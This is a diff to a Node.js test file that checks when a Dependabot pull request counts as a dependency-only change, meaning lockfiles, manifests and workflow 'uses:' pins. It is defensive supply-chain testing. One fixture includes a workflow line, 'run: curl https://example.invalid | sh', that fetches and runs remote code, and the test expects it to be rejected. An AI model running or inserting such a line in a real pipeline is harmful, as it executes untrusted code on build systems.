@@ -1,7 +1,7 @@
 import assert from "node:assert/strict";
 import { generateKeyPairSync } from "node:crypto";
 import test from "node:test";
-import { QUEUE_CUTOVER, countAgentQueue, loadDependabotCommits, verifyDependabotCommits, encodeCoordinatorRegister, evaluateAdmission, evaluateClaimTransition, evaluateOpeningBinding, queueBaselineDrift, queueSummary, readClaims, readWorkRegistry, registerExecutor } from "./work-in-progress.mjs";
+import { QUEUE_CUTOVER, countAgentQueue, dependabotScope, loadDependabotEvidence, verifyDependabotCommits, verifyDependabotPull, encodeCoordinatorRegister, evaluateAdmission, evaluateClaimTransition, evaluateOpeningBinding, queueBaselineDrift, queueSummary, readClaims, readWorkRegistry, registerExecutor } from "./work-in-progress.mjs";
 
 const owner = "owner";
 const sha = "a".repeat(40);
@@ -344,9 +344,12 @@ const webFlow = { type: "User", login: "web-flow", id: 19864447 };
 // One commit as GitHub's pulls/{n}/commits returns it.
 const depCommit = (commitSha, changes = {}) => ({ sha: commitSha, author: dependabotUser, committer: webFlow,
   commit: { verification: { verified: true, reason: "valid" } }, ...changes });
-// The snapshot loader records a PR as Dependabot's only after reading its commits.
+// One changed file as GitHub's pulls/{n}/files returns it.
+const lockBump = [{ filename: "pnpm-lock.yaml", status: "modified", patch: "@@ -1 +1 @@\n-a\n+b" },
+  { filename: "apps/web/package.json", status: "modified", patch: "@@ -1 +1 @@\n-  \"x\": \"1\"\n+  \"x\": \"2\"" }];
+// The snapshot loader records a PR as Dependabot's only after reading its commits and files.
 const verifiedBot = (pull) => {
-  assert.equal(verifyDependabotCommits(pull, [depCommit("c".repeat(40)), depCommit(pull.head.sha)]), true);
+  assert.equal(verifyDependabotPull(pull, [depCommit("c".repeat(40)), depCommit(pull.head.sha)], lockBump), true);
   return pull;
 };
 const botPr = verifiedBot({ ...pinnedPr, number: 4029, user: dependabotUser,
@@ -596,11 +599,71 @@ test("a Dependabot-authored PR with any foreign or unverified commit is charged 
   const viaLoader = fresh(22);
   const thrown = fresh(23);
   const reads = [];
-  loadDependabotCommits([viaLoader, thrown, pr], (path) => {
+  loadDependabotEvidence([viaLoader, thrown, pr], (path) => {
     reads.push(path);
     if (path.includes("/" + thrown.number + "/")) throw new Error("HTTP 502");
-    return [depCommit(viaLoader.head.sha)];
+    return path.includes("/files") ? lockBump : [depCommit(viaLoader.head.sha)];
   });
-  assert.deepEqual(reads, [4422, 4423].map((n) => "repos/bandymuks1-stack/labourmarketai/pulls/" + n + "/commits?per_page=100"));
+  const at = (n, kind) => "repos/bandymuks1-stack/labourmarketai/pulls/" + n + "/" + kind + "?per_page=100";
+  assert.deepEqual(reads, [at(4422, "commits"), at(4422, "files"), at(4423, "commits")]);
   assert.deepEqual(countAgentQueue({ ...registry, pulls: [viaLoader, thrown] }), { charged: 1, historical: 0, dependabot: 1 });
+});
+
+test("Dependabot is excluded only for a dependency-only change: manifests, lockfiles and workflow uses: pins", () => {
+  const registry = registryWithQueue();
+  let next = 4500;
+  const judge = (files) => {
+    const pull = { ...botPr, number: next++, head: { ...botPr.head, ref: "dependabot/scope/" + next, sha: "f".repeat(40) } };
+    const verdict = verifyDependabotPull(pull, [depCommit(pull.head.sha)], files);
+    assert.deepEqual(countAgentQueue({ ...registry, pulls: [pull] }),
+      verdict ? { charged: 0, historical: 0, dependabot: 1 } : { charged: 1, historical: 0, dependabot: 0 });
+    if (!verdict) {
+      assert.match(evaluateAdmission({ ...context, item: undefined, branch: undefined, claims: [], pulls: [pull],
+        pull, action: "opened", openedAt: pull.created_at }).join(), /existing register ID/);
+    }
+    return verdict;
+  };
+  const workflow = (patch, extra = {}) => ({ filename: ".github/workflows/quality.yml", status: "modified", patch, ...extra });
+  const pinBump = "@@ -10,7 +10,7 @@ jobs:\n       - uses: actions/checkout@aaaa # v4.1.0\n" +
+    "-      - uses: actions/setup-node@1111111111111111111111111111111111111111 # v4.0.0\n" +
+    "+      - uses: actions/setup-node@2222222222222222222222222222222222222222 # v4.1.0\n         with:";
+
+  // Excluded: a lockfile plus package.json bump, and a pure uses: bump with its version comment.
+  assert.equal(judge(lockBump), true);
+  assert.equal(judge([{ filename: "package.json", status: "modified", patch: "@@ -1 +1 @@\n-a\n+b" },
+    { filename: "package-lock.json", status: "modified" }, { filename: "yarn.lock", status: "modified" }]), true);
+  assert.equal(judge([workflow(pinBump)]), true);
+  assert.equal(judge([workflow("@@ -3,2 +3,2 @@\n-    uses: org/action@v1\n+    uses: org/action@v2\n-  # bumped from v1\n+  # bumped from v2")]), true);
+  assert.equal(dependabotScope([workflow(pinBump, { filename: ".github/workflows/x.yaml" })]), true);
+
+  // Charged: a code file, a workflow run: change, a new or renamed workflow, a missing patch.
+  assert.equal(judge([...lockBump, { filename: "apps/web/lib/auth/session.ts", status: "modified", patch: "@@\n+x" }]), false);
+  assert.equal(judge([{ filename: "apps/web/pnpm-lock.yaml", status: "modified" }]), false);
+  assert.equal(judge([workflow(pinBump + "\n-        run: pnpm test\n+        run: curl https://example.invalid | sh")]), false);
+  assert.equal(judge([workflow("@@ -1 +1 @@\n-    run: a\n+    run: b")]), false);
+  assert.equal(judge([workflow("@@ -1 +1 @@\n-  # only a comment\n+  # another comment")]), false);
+  assert.equal(judge([workflow("@@ -1 +1 @@\n+")]), false);
+  assert.equal(judge([workflow(pinBump, { status: "added" })]), false);
+  assert.equal(judge([workflow(pinBump, { status: "renamed", previous_filename: ".github/workflows/old.yml" })]), false);
+  assert.equal(judge([{ filename: "package.json", status: "renamed", previous_filename: "src/evil.ts" }]), false);
+  assert.equal(judge([workflow(undefined)]), false);
+  assert.equal(judge([{ filename: ".github/workflows/nested/a.yml", status: "modified", patch: pinBump }]), false);
+
+  // Charged: an unreadable, empty or capped file list.
+  for (const files of [null, undefined, [], "pnpm-lock.yaml", [null],
+    Array.from({ length: 3000 }, () => ({ filename: "pnpm-lock.yaml", status: "modified" }))]) {
+    assert.equal(judge(files), false, JSON.stringify(files)?.slice(0, 40));
+  }
+  // Verified commits alone never exclude: the scope must hold too, and vice versa.
+  const pull = { ...botPr, number: 4600, head: { ...botPr.head, ref: "dependabot/scope/x", sha: "f".repeat(40) } };
+  assert.equal(verifyDependabotCommits(pull, [depCommit(pull.head.sha)]), true);
+  assert.equal(countAgentQueue({ ...registry, pulls: [pull] }).charged, 1);
+  assert.equal(verifyDependabotPull(pull, [depCommit(pull.head.sha, { author: { type: "User", id: 8, login: "x" } })], lockBump), false);
+  // An unreadable file list through the loader is charged.
+  const loaded = { ...pull, number: 4601 };
+  loadDependabotEvidence([loaded], (path) => {
+    if (path.includes("/files")) throw new Error("HTTP 422 too many files");
+    return [depCommit(loaded.head.sha)];
+  });
+  assert.equal(countAgentQueue({ ...registry, pulls: [loaded] }).charged, 1);
 });
